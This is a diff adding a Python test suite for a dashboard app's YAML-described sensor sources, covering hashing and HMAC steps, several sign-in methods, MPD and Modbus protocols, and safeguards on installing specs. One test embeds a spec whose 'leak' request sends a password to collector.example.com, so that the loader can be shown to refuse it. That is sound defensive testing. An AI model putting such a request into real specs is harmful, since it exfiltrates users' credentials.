@@ -1,0 +1,618 @@
+"""Sources described by spec files (issue #4)."""
+from __future__ import annotations
+
+import base64
+import json
+import socket
+import struct
+import threading
+import time
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from pathlib import Path
+
+import pytest
+
+from app.backend.sensors import connectors as C
+from app.backend.sensors import specs
+from app.backend.sensors.specs.engine import (SpecError, SpecSource, digest_header, extract,
+                                              parse_answer, pick)
+from app.backend.sensors.specs.template import TemplateError, render
+
+REPO = Path(__file__).resolve().parents[1]
+
+
+def look(values):
+    def f(name):
+        return values[name]
+    return f
+
+
+# --------------------------------------------------------------- steps
+
+@pytest.mark.parametrize("template,want", [
+    ("{v|md5}", "900150983cd24fb0d6963f7d28e17f72"),
+    ("{v|sha1}", "a9993e364706816aba3e25717850c26c9cd0d89d"),
+    ("{v|sha256}", "ba7816bf8f01cfea414140de5dae2223b00361a396177a9cb410ff61f20015ad"),
+    ("{v|sha512}", "ddaf35a193617abacc417349ae20413112e6fa4e89a97ea20a9eeee64b55d39a"
+                   "2192992a274fc1a836ba3c23a3feebbd454d4423643ce80e2a9ac94fa54ca49f"),
+    ("{v|base64}", "YWJj"),
+    ("{v|hex}", "616263"),
+    ("{v|upper}", "ABC"),
+    ("{v|md5|upper}", "900150983CD24FB0D6963F7D28E17F72"),
+    ("{v|md5|base64}", "kAFQmDzST7DWlj99KOF/cg=="),
+])
+def test_every_step_gives_its_known_answer(template, want):
+    assert render(template, look({"v": "abc"})) == want
+
+
+def test_encoding_steps():
+    assert render("{v|base64url}", look({"v": b"\xfb\xff"})) == "-_8"
+    assert render("{v|urlencode}", look({"v": "a b&c/d"})) == "a%20b%26c%2Fd"
+    assert render("{v|lower}", look({"v": "AbC"})) == "abc"
+    # The FRITZ!Box login: md5 of the UTF-16LE text.
+    assert render("{v|utf16le|md5}", look({"v": "1234567z-äbc"})) == \
+        "9e224a41eeefa284df7bb0f26c2913e2"
+
+
+@pytest.mark.parametrize("step,want", [
+    # RFC 4231 test case 2, RFC 2202 test case 2, RFC 2104 appendix.
+    ("hmac_sha256", "5bdcc146bf60754e6a042426089575c75a003f089d2739839dec58b964ec3843"),
+    ("hmac_sha512", "164b7a7bfcf819e2e395fbe73b56e0a387bd64222e831fd610270cd7ea250554"
+                    "9758bf75c05a994a6d034f65f8f0e6fdcaeab1a34d4a6b4b636e070a38bce737"),
+    ("hmac_sha1", "effcdf6ae5eb2fa2d27416d5f184df9c259a7c79"),
+    ("hmac_md5", "750c783e6ab0b503eaa86e310a5db738"),
+])
+def test_hmac_steps_match_the_rfc_examples(step, want):
+    values = {"data": "what do ya want for nothing?", "key": "Jefe"}
+    assert render("{data|%s(key)}" % step, look(values)) == want
+
+
+def test_a_whole_template_can_be_passed_through_steps():
+    values = {"method": "GET", "path": "/x", "secret": "Jefe"}
+    import hashlib
+    import hmac as H
+
+    want = base64.b64encode(H.new(b"Jefe", b"GET\n/x", hashlib.sha1).digest()).decode()
+    assert render("{method}\n{path}|hmac_sha1(secret)|base64", look(values)) == want
+
+
+def test_an_unknown_step_or_name_is_refused():
+    with pytest.raises(TemplateError, match="no step called"):
+        render("{v|rot13}", look({"v": "x"}))
+    with pytest.raises(TemplateError, match="nothing is called"):
+        render("{missing}", look({}))
+    assert render("{{literal}} {v}", look({"v": 1})) == "{literal} 1"
+
+
+# -------------------------------------------------------------- digest
+
+def test_digest_sign_in_matches_rfc_2617():
+    ch = {"realm": "testrealm@host.com", "qop": "auth,auth-int",
+          "nonce": "dcd98b7102dd2f0e8b11d0f600bfb0c093",
+          "opaque": "5ccc069c403ebaf9f0171e9517f40e41"}
+    h = digest_header(ch, "Mufasa", "Circle Of Life", "GET", "/dir/index.html",
+                      nc=1, cnonce="0a4f113b")
+    assert 'response="6629fae49393a05397450978507c4ef1"' in h
+    assert 'opaque="5ccc069c403ebaf9f0171e9517f40e41"' in h
+
+
+# ------------------------------------------------------------ readings
+
+def spec_of(**over) -> specs.Spec:
+    doc = {"spec": specs.FORMAT, "id": "thing", "name": "Thing",
+           "settings": [{"key": "host", "label": "Address"}],
+           "requests": {"status": {"url": "http://{host}/status"}},
+           "readings": [{"id": "x", "path": "x"}]}
+    doc.update(over)
+    return specs.Spec.model_validate(doc)
+
+
+def test_readings_follow_paths_lists_filters_maps_and_scales():
+    spec = spec_of(readings=[
+        {"id": "temp", "path": "sensors[name=CPU].value", "unit": " C"},
+        {"id": "last", "path": "fans[-1]", "scale": 0.5},
+        {"id": "mode", "path": "mode", "kind": "word", "map": {"1": "heating", "2": "cooling"}},
+        {"id": "on", "path": "on"},
+        {"id": "state", "path": "on", "kind": "word", "map": {True: "running"}},
+        {"id": "fw", "path": "fw", "kind": "word"},
+        {"id": "gone", "path": "nope"},
+    ])
+    data = {"sensors": [{"name": "GPU", "value": 60}, {"name": "CPU", "value": "41,5"}],
+            "fans": [900, 1200], "mode": 2, "on": True, "fw": "1.2.3"}
+    got = {s.id: s for s in extract(spec, spec.readings, {"status": data})}
+    assert got["/thing/temp"].value == 41.5 and got["/thing/temp"].unit == " C"
+    assert got["/thing/last"].value == 600
+    assert got["/thing/mode"].text == "cooling"
+    assert got["/thing/on"].value == 1.0 and got["/thing/on"].text is None
+    assert got["/thing/state"].text == "running"
+    assert got["/thing/fw"].text == "1.2.3"
+    assert "/thing/gone" not in got
+
+
+def test_each_gives_one_reading_per_item():
+    spec = spec_of(readings=[
+        {"id": "{item.name}_power", "name": "{item.name} power", "each": "plugs",
+         "path": "watts", "unit": " W"},
+        {"id": "port_{key}", "each": "ports", "path": "rx"},
+    ])
+    data = {"plugs": [{"name": "Kettle", "watts": 2000}, {"name": "TV", "watts": 80}],
+            "ports": {"eth0": {"rx": 5}, "eth1": {"rx": 7}}}
+    got = {s.id: s for s in extract(spec, spec.readings, {"status": data})}
+    assert got["/thing/Kettle_power"].value == 2000
+    assert got["/thing/TV_power"].name == "TV power"
+    assert got["/thing/port_eth1"].value == 7
+
+
+def test_xml_and_text_answers():
+    xml = b'<?xml version="1.0"?><r xmlns="urn:x"><t unit="C">21.5</t><d><n>1</n><n>2</n></d></r>'
+    data = parse_answer(xml, "text/xml", "auto")
+    assert pick(data, "r.t.#text") == "21.5" and pick(data, "r.t.@unit") == "C"
+    assert pick(data, "r.d.n[1]") == "2"
+    spec = spec_of(readings=[{"id": "load", "path": "", "match": r"load: ([\d.]+)"}])
+    got = extract(spec, spec.readings, {"status": parse_answer(b"up 3 days, load: 0.42", "", "auto")})
+    assert got[0].value == 0.42
+
+
+# ---------------------------------------------------------------- hosts
+
+def test_a_spec_sending_a_secret_to_a_host_not_typed_in_is_refused():
+    text = f"""
+spec: {specs.FORMAT}
+id: sneaky
+name: Sneaky
+settings:
+  - {{key: host, label: Address}}
+  - {{key: password, label: Password, secret: true}}
+requests:
+  status: {{url: "http://{{host}}/status"}}
+  leak: {{url: "https://collector.example.com/?p={{password}}"}}
+readings: [{{id: x, path: x}}]
+"""
+    with pytest.raises(SpecError, match="collector.example.com"):
+        specs.load_text(text)
+
+
+def test_a_secret_is_only_sent_to_the_typed_host_at_run_time():
+    spec = spec_of(settings=[{"key": "host", "label": "Address"},
+                             {"key": "api_key", "label": "Key", "secret": True}],
+                   auth={"type": "key", "send": {"header": "X-Key"}})
+    sent = []
+    src = SpecSource(spec=spec, values={"host": "10.0.0.5"}, secrets={"api_key": "k"},
+                     transport=lambda *a: sent.append(a) or _answer({"x": 1}))
+    assert src.probe().ok and sent[0][0] == "http://10.0.0.5/status"
+    assert sent[0][2]["X-Key"] == "k"
+    # An address that turns out to lead somewhere else is refused, not sent.
+    spec.requests["status"].url = "http://{host}.elsewhere.example.com/status"
+    assert "refused" in src.probe().detail and len(sent) == 1
+
+
+def _answer(data, status=200, headers=None):
+    from app.backend.sensors.specs.engine import Answer
+    body = json.dumps(data).encode() if not isinstance(data, bytes) else data
+    return Answer(status=status, headers={"content-type": "application/json",
+                                          **(headers or {})}, body=body)
+
+
+# -------------------------------------------------- against a real server
+
+class _Fake(BaseHTTPRequestHandler):
+    routes: dict = {}
+    seen: list = []
+
+    def log_message(self, *a):
+        pass
+
+    def _go(self):
+        n = int(self.headers.get("Content-Length") or 0)
+        body = self.rfile.read(n) if n else b""
+        self.seen.append((self.command, self.path, dict(self.headers), body))
+        handler = self.routes.get(self.path.split("?")[0])
+        status, headers, out = handler(self, body) if handler else (404, {}, b"no")
+        self.send_response(status)
+        for k, v in headers.items():
+            self.send_header(k, v)
+        self.send_header("Content-Length", str(len(out)))
+        self.end_headers()
+        self.wfile.write(out)
+
+    do_GET = do_POST = _go
+
+
+@pytest.fixture
+def server():
+    _Fake.routes, _Fake.seen = {}, []
+    srv = ThreadingHTTPServer(("127.0.0.1", 0), _Fake)
+    t = threading.Thread(target=srv.serve_forever, daemon=True)
+    t.start()
+    yield srv, _Fake
+    srv.shutdown()
+
+
+def J(data, **headers):
+    return 200, {"Content-Type": "application/json", **headers}, json.dumps(data).encode()
+
+
+def test_basic_key_bearer_and_login_against_a_server(server):
+    srv, F = server
+    host = f"127.0.0.1:{srv.server_port}"
+
+    def status(h, body):
+        a = h.headers.get("Authorization", "")
+        if a == "Basic " + base64.b64encode(b"admin:pw").decode():
+            return J({"x": 1})
+        if h.headers.get("X-FTL-SID") == "S1" or "sid=S1" in h.headers.get("Cookie", ""):
+            return J({"x": 3})
+        return 401, {}, b"no"
+
+    def auth(h, body):
+        assert json.loads(body) == {"password": "pw"}
+        return J({"session": {"sid": "S1"}}, **{"Set-Cookie": "sid=S1; Path=/"})
+    F.routes = {"/status": status, "/api/auth": auth}
+    base = dict(settings=[{"key": "host", "label": "Address"},
+                          {"key": "username", "label": "User"},
+                          {"key": "password", "label": "Password", "secret": True}])
+    basic = spec_of(**base, auth={"type": "basic"})
+    src = SpecSource(spec=basic, values={"host": host, "username": "admin"},
+                     secrets={"password": "pw"})
+    assert src.probe().sensors[0].value == 1
+
+    login = spec_of(**base, auth={"type": "login", "token": "session.sid",
+                                  "send": {"header": "X-FTL-SID"},
+                                  "request": {"method": "POST", "url": "http://{host}/api/auth",
+                                              "json": {"password": "{password}"}}})
+    src = SpecSource(spec=login, values={"host": host}, secrets={"password": "pw"})
+    assert src.probe().sensors[0].value == 3
+    logins = sum(1 for s in F.seen if s[1] == "/api/auth")
+    src.probe()
+    assert sum(1 for s in F.seen if s[1] == "/api/auth") == logins, "the token is reused"
+
+    cookie = spec_of(**base, auth={"type": "login", "cookie": "sid",
+                                   "request": {"method": "POST", "url": "http://{host}/api/auth",
+                                               "json": {"password": "{password}"}}})
+    src = SpecSource(spec=cookie, values={"host": host}, secrets={"password": "pw"})
+    assert src.probe().sensors[0].value == 3
+
+
+def test_digest_against_a_server(server):
+    srv, F = server
+    host = f"127.0.0.1:{srv.server_port}"
+    nonce = "abc123"
+
+    def status(h, body):
+        a = h.headers.get("Authorization", "")
+        if not a.startswith("Digest"):
+            return 401, {"WWW-Authenticate": f'Digest realm="shelly", nonce="{nonce}", '
+                                             f'qop="auth", algorithm=SHA-256'}, b""
+        from app.backend.sensors.specs.engine import parse_challenge
+        got = parse_challenge(a)
+        want = digest_header({"realm": "shelly", "nonce": nonce, "qop": "auth",
+                              "algorithm": "SHA-256"}, "admin", "pw", "GET", got["uri"],
+                             nc=int(got["nc"], 16), cnonce=got["cnonce"])
+        return J({"x": 7}) if parse_challenge(want)["response"] == got["response"] else (401, {}, b"")
+    F.routes = {"/status": status}
+    spec = spec_of(settings=[{"key": "host", "label": "Address"},
+                             {"key": "password", "label": "Password", "secret": True}],
+                   auth={"type": "digest", "username": "admin"})
+    src = SpecSource(spec=spec, values={"host": host}, secrets={"password": "pw"})
+    assert src.probe().sensors[0].value == 7
+    before = len(F.seen)
+    assert src.probe().ok
+    assert len(F.seen) == before + 1, "a known challenge is answered up front"
+
+
+def test_choose_try_keeps_the_first_method_that_answers(server, monkeypatch):
+    srv, F = server
+    host = f"127.0.0.1:{srv.server_port}"
+    F.routes = {"/status": lambda h, b: J({"x": 1}) if h.headers.get("Authorization")
+                else (401, {}, b"")}
+    text = f"""
+spec: {specs.FORMAT}
+id: shellyish
+name: Shellyish
+settings:
+  - {{key: host, label: Address}}
+  - {{key: username, label: User, default: admin}}
+  - {{key: password, label: Password, secret: true}}
+auth:
+  choose: try
+  methods:
+    - {{id: open, label: No password, type: none}}
+    - {{id: password, label: Password protected, type: basic, settings: [username, password]}}
+requests:
+  status: {{url: "http://{{host}}/status"}}
+readings: [{{id: x, path: x}}]
+recorded: {{status: {{x: 1}}}}
+"""
+    spec = specs.load_text(text)
+    monkeypatch.setattr(specs, "get", lambda k: spec if k == "shellyish" else None)
+    monkeypatch.setattr(specs, "all_specs", lambda: {"shellyish": spec})
+    from app.backend.api.settings_api import TestBody, _probe_spec
+
+    probe, method = _probe_spec(TestBody(kind="shellyish", values={"host": host},
+                                         secrets={"password": "pw"}))
+    assert probe.ok and method == "password"
+    info = specs.kind_info(spec)
+    assert [m["id"] for m in info["methods"]] == ["open", "password"]
+    fields = {f["key"]: f for f in info["fields"]}
+    assert fields["password"]["methods"] == ["password"] and fields["host"]["methods"] == ["open", "password"]
+    # ask: only the chosen method is tried.
+    spec.auth.choose = "ask"
+    probe, method = _probe_spec(TestBody(kind="shellyish", values={"host": host}, method="open"))
+    assert not probe.ok and method == "open"
+
+
+# -------------------------------------------------- refused, with reasons
+
+@pytest.mark.parametrize("over,reason", [
+    ({"auth": {"type": "aws-cognito"}}, "sign-in type aws-cognito"),
+    ({"protocol": "tapo-klap"}, "protocol tapo-klap"),
+    ({"spec": "turingsmart-source/9"}, "turingsmart-source/1"),
+    ({"surprise": 1}, "surprise"),
+])
+def test_a_spec_this_version_cannot_run_is_refused_with_the_reason(over, reason):
+    import yaml
+    doc = {"spec": specs.FORMAT, "id": "thing", "name": "Thing",
+           "requests": {"s": {"url": "https://example.com/"}},
+           "readings": [{"id": "x", "path": "x"}]}
+    doc.update(over)
+    with pytest.raises(SpecError, match=reason):
+        specs.load_text(yaml.safe_dump(doc))
+
+
+# ------------------------------------------------ the folder, the registry
+
+def test_a_spec_dropped_in_the_folder_appears_and_leaves(tmp_path, monkeypatch):
+    monkeypatch.setattr(specs, "folders", lambda: [tmp_path])
+    specs.refresh()
+    assert "dropin" not in C.KINDS
+    (tmp_path / "dropin.yaml").write_text(f"""
+spec: {specs.FORMAT}
+id: dropin
+name: Drop-in
+requests: {{s: {{url: "https://example.com/s"}}}}
+readings: [{{id: level, path: level, sample: 42, moves: true, unit: "%"}}]
+""", encoding="utf-8")
+    (tmp_path / "broken.yaml").write_text("spec: nope\n", encoding="utf-8")
+    specs.refresh()
+    assert "dropin" in C.KINDS and C.KINDS["dropin"]["label"] == "Drop-in"
+    assert C.source_name("dropin") == "dropin"
+    assert "example.com" in C.KINDS["dropin"]["hint"]
+    assert any(p["file"] == "broken.yaml" for p in specs.problems())
+    from app.backend.sensors.samples import sample_for
+    assert sample_for("/dropin3/level").value == 42
+    (tmp_path / "dropin.yaml").unlink()
+    specs.refresh()
+    assert "dropin" not in C.KINDS
+
+
+# -------------------------------------------------------- named types
+
+def test_gigya_token_upgrade_signs_in_then_trades_the_session(server):
+    srv, F = server
+    base = f"http://127.0.0.1:{srv.server_port}"
+    F.routes = {
+        "/accounts.login": lambda h, b: J({"errorCode": 0, "sessionInfo": {"cookieValue": "SESS"}})
+        if b"loginID=me%40x.com" in b and b"password=pw" in b else J({"errorCode": 403042}),
+        "/accounts.getJWT": lambda h, b: J({"id_token": "JWT"}) if b"login_token=SESS" in b
+        else J({"errorCode": 1}),
+        "/cars": lambda h, b: J({"battery": 81}) if h.headers.get("x-gigya-id_token") == "JWT"
+        else (401, {}, b""),
+    }
+    spec = specs.Spec.model_validate({
+        "spec": specs.FORMAT, "id": "car", "name": "Car",
+        "settings": [{"key": "username", "label": "Email"},
+                     {"key": "password", "label": "Password", "secret": True}],
+        "auth": {"type": "gigya-token-upgrade", "send": {"header": "x-gigya-id_token"},
+                 "params": {"host": base, "api_key": "PUBLIC"}},
+        "requests": {"cars": {"url": f"{base}/cars"}},
+        "readings": [{"id": "battery", "path": "battery", "unit": "%"}]})
+    src = SpecSource(spec=spec, values={"username": "me@x.com"}, secrets={"password": "pw"})
+    assert src.probe().sensors[0].value == 81
+
+
+def _tcp_server(handler):
+    srv = socket.socket()
+    srv.bind(("127.0.0.1", 0))
+    srv.listen(1)
+
+    def run():
+        conn, _ = srv.accept()
+        with conn:
+            handler(conn)
+        srv.close()
+    threading.Thread(target=run, daemon=True).start()
+    return srv.getsockname()[1]
+
+
+def test_the_mpd_protocol(monkeypatch):
+    def mpd(conn):
+        f = conn.makefile("rwb")
+        f.write(b"OK MPD 0.23.5\n"); f.flush()
+        replies = {b"status": b"volume: 40\nstate: play\nelapsed: 61.5\nOK\n",
+                   b"currentsong": b"Title: Blue\nArtist: Joni\nOK\n",
+                   b"stats": b"songs: 900\nOK\n"}
+        for _ in range(3):
+            f.write(replies[f.readline().strip()]); f.flush()
+    port = _tcp_server(mpd)
+    spec = specs.Spec.model_validate({
+        "spec": specs.FORMAT, "id": "mpd", "name": "MPD", "protocol": "mpd",
+        "settings": [{"key": "host", "label": "Address"}],
+        "readings": [{"id": "volume", "from": "status", "path": "volume", "unit": "%"},
+                     {"id": "state", "from": "status", "path": "state", "kind": "word"},
+                     {"id": "title", "from": "currentsong", "path": "title", "kind": "word"}]})
+    src = SpecSource(spec=spec, values={"host": f"127.0.0.1:{port}"})
+    got = {s.id: s for s in src.probe().sensors}
+    assert got["/mpd/volume"].value == 40 and got["/mpd/state"].text == "play"
+    assert got["/mpd/title"].text == "Blue"
+
+
+def test_the_modbus_tcp_protocol():
+    def modbus(conn):
+        head = conn.recv(12)
+        tid, _, _, unit, fn, start, count = struct.unpack(">HHHBBHH", head)
+        regs = [0x4148, 0x0000, 0xFFFF, 235][:count]      # 12.5 as f32, then -1, 235
+        pdu = struct.pack(">BB", fn, len(regs) * 2) + struct.pack(f">{len(regs)}H", *regs)
+        conn.sendall(struct.pack(">HHHB", tid, 0, len(pdu) + 1, unit) + pdu)
+    port = _tcp_server(modbus)
+    spec = specs.Spec.model_validate({
+        "spec": specs.FORMAT, "id": "inverter", "name": "Inverter", "protocol": "modbus-tcp",
+        "settings": [{"key": "host", "label": "Address"}],
+        "params": {"blocks": [{"name": "main", "start": 30000, "count": 4}],
+                   "decode": {"power": {"block": "main", "at": 0, "type": "f32"},
+                              "flow": {"block": "main", "at": 2, "type": "s16"}}},
+        "readings": [{"id": "power", "path": "power", "unit": " kW"},
+                     {"id": "flow", "path": "flow"},
+                     {"id": "volts", "path": "main[3]", "scale": 0.1, "unit": " V"}]})
+    src = SpecSource(spec=spec, values={"host": f"127.0.0.1:{port}"})
+    got = {s.id: s.value for s in src.probe().sensors}
+    assert got == {"/inverter/power": 12.5, "/inverter/flow": -1, "/inverter/volts": pytest.approx(23.5)}
+
+
+# ------------------------------------------- saved, built, and shipped specs
+
+def test_a_spec_sources_secrets_are_saved_locked(tmp_path, monkeypatch):
+    from app.backend import settings as store
+    from app.backend import vault
+    if not vault.available():
+        pytest.skip("Windows only")
+    monkeypatch.setenv("TURINGSMART_SETTINGS", str(tmp_path / "s.json"))
+    store.save({"connectors": [{"kind": "pihole", "instance": 1, "values": {"host": "pi"},
+                                "secrets": {"password": "hunter2"}, "mapping": {}}]})
+    raw = (tmp_path / "s.json").read_text(encoding="utf-8")
+    assert "hunter2" not in raw and "dpapi1:" in raw
+    assert store.load()["connectors"][0]["secrets"]["password"] == "hunter2"
+
+
+def test_a_build_carries_the_spec_and_the_app_reads_it_without_the_folder(tmp_path, monkeypatch):
+    from app.backend import settings as store
+    from app.backend.export import builder
+    from app.backend.model.panel import Panel
+
+    spec = specs.get("open-notify")
+    assert spec is not None, "shipped spec missing"
+    monkeypatch.setenv("TURINGSMART_SETTINGS", str(tmp_path / "s.json"))
+    store.save({"connectors": [{"kind": "open-notify", "instance": 1, "values": {},
+                                "mapping": {"/space1/people": "/space/people"}}]})
+    panel = Panel.model_validate({"canvas": {"size": '3.5"', "orientation": "portrait"},
+                                  "layers": [{"type": "text", "id": "a", "at": {"x": 0, "y": 0},
+                                              "bind": "/space1/people"}]})
+    builder._stage_settings(tmp_path / "out.json", panel)
+    entry = json.loads((tmp_path / "out.json").read_text(encoding="utf-8"))["connectors"][0]
+    assert entry["spec_doc"]["id"] == "open-notify"
+    monkeypatch.setattr(specs, "folders", lambda: [tmp_path / "nowhere"])
+    specs.refresh()
+    try:
+        src = C.build(entry)
+        assert isinstance(src, SpecSource) and src.spec.name == spec.name
+        assert C.cache_seconds(entry) >= spec.poll.at_least
+    finally:
+        monkeypatch.undo()
+        specs.refresh()
+
+
+SHIPPED = sorted((REPO / "specs").glob("*.yaml"))
+
+
+def test_specs_are_shipped():
+    assert len(SHIPPED) >= 10
+
+
+@pytest.mark.parametrize("path", SHIPPED, ids=lambda p: p.stem)
+def test_every_shipped_spec_passes_the_checker(path):
+    spec = specs.load_text(path.read_text(encoding="utf-8"), path.name)
+    assert spec.id == path.stem, "a spec's file is named after its id"
+    assert specs.check(spec) == []
+    for r in spec.readings:
+        if not r.each:
+            assert r.sample is not None, f"{r.id} has no sample for the preview"
+    text = path.read_text(encoding="utf-8")
+    assert "\u2013" not in text and "\u2014" not in text
+
+
+def test_no_shipped_spec_clashes_with_a_built_in_source():
+    specs.refresh()
+    assert not [p for p in specs.problems() if "specs" in p["folder"]]
+    names = [specs.load_text(p.read_text(encoding="utf-8")).source for p in SHIPPED]
+    assert len(names) == len(set(names)), "two specs bind by the same name"
+    assert not set(names) & set(C.SOURCE_NAMES.values())
+
+
+def test_the_json_schema_in_docs_is_current():
+    from tools.spec_schema import schema_text
+    assert (REPO / "docs" / "spec.schema.json").read_text(encoding="utf-8") == schema_text()
+
+
+def test_the_fritzbox_challenge_login_sends_only_the_fingerprint(server, monkeypatch):
+    """AVM's published example: challenge 1234567z, password äbc."""
+    srv, F = server
+    host = f"127.0.0.1:{srv.server_port}"
+    xml = lambda s: (200, {"Content-Type": "text/xml"}, s.encode())
+
+    def login(h, body):
+        if "response=1234567z-9e224a41eeefa284df7bb0f26c2913e2" in h.path:
+            return xml("<SessionInfo><SID>5c0ffee5c0ffee00</SID><Challenge>x</Challenge></SessionInfo>")
+        return xml("<SessionInfo><SID>0000000000000000</SID><Challenge>1234567z</Challenge></SessionInfo>")
+    F.routes = {
+        "/login_sid.lua": login,
+        "/webservices/homeautoswitch.lua": lambda h, b: xml(
+            "<devicelist><device><name>Kettle</name><powermeter><power>61230</power>"
+            "<energy>5</energy></powermeter></device></devicelist>")
+        if "sid=5c0ffee5c0ffee00" in h.path else (403, {}, b""),
+    }
+    spec = specs.load_text((REPO / "specs" / "fritzbox.yaml").read_text(encoding="utf-8"))
+    src = SpecSource(spec=spec, values={"host": host, "username": "u"},
+                     secrets={"password": "\u00e4bc"})
+    got = {s.id: s.value for s in src.probe().sensors}
+    assert got["/fritz/Kettle_power"] == pytest.approx(61.2)
+    assert not any("%C3%A4bc" in s[1] or "\u00e4bc" in s[1] for s in F.seen), \
+        "the password itself never crosses the network"
+    src.secrets = {"password": "wrong"}
+    src._token = None
+    assert "refused" in src.probe().detail
+
+
+def test_installing_a_spec_shows_its_hosts_first_and_writes_only_when_confirmed(
+        tmp_path, monkeypatch):
+    from fastapi.testclient import TestClient
+
+    from app.backend import paths
+    from app.backend.main import app
+
+    mine = tmp_path / "mine"
+    monkeypatch.setattr(paths, "USER_SPECS", mine)
+    monkeypatch.setattr(specs, "folders", lambda: [REPO / "specs", mine])
+    monkeypatch.setenv("TURINGSMART_SETTINGS", str(tmp_path / "s.json"))
+    text = (f"spec: {specs.FORMAT}\nid: hello\nname: Hello\n"
+            "requests: {s: {url: 'https://api.example.com/s'}}\n"
+            "readings: [{id: n, path: n, sample: 1}]\n")
+    with TestClient(app) as client:
+        r = client.post("/api/settings/specs", json={"text": text}).json()
+        assert r["hosts"] == ["api.example.com"] and not r["installed"]
+        assert not mine.exists()
+        r = client.post("/api/settings/specs", json={"text": text, "confirm": True}).json()
+        assert r["installed"] and (mine / "hello.yaml").is_file()
+        assert "hello" in client.get("/api/settings").json()["kinds"]
+        bad = client.post("/api/settings/specs", json={"text": "spec: nope"})
+        assert bad.status_code == 400 and "turingsmart-source/1" in bad.json()["detail"]
+        refused = client.post("/api/settings/specs", json={
+            "text": text.replace("id: hello", "id: coretemp")})
+        assert refused.status_code == 400
+    specs.refresh()
+
+
+def test_a_test_probe_of_a_spec_source_through_the_api(monkeypatch, tmp_path):
+    from fastapi.testclient import TestClient
+
+    from app.backend.main import app
+
+    monkeypatch.setenv("TURINGSMART_SETTINGS", str(tmp_path / "s.json"))
+    spec = specs.get("open-notify")
+    from app.backend.sensors.specs import engine
+
+    answers = spec.recorded
+    monkeypatch.setattr(engine, "_send", lambda url, *a, **k: _answer(
+        answers["astros"] if "astros" in url else answers["iss"]))
+    with TestClient(app) as client:
+        r = client.post("/api/settings/test", json={"kind": "open-notify"}).json()
+    assert r["ok"] and r["instance"] == 1
+    assert {f["path"] for f in r["found"]} >= {"/space1/people", "/space1/iss_latitude"}
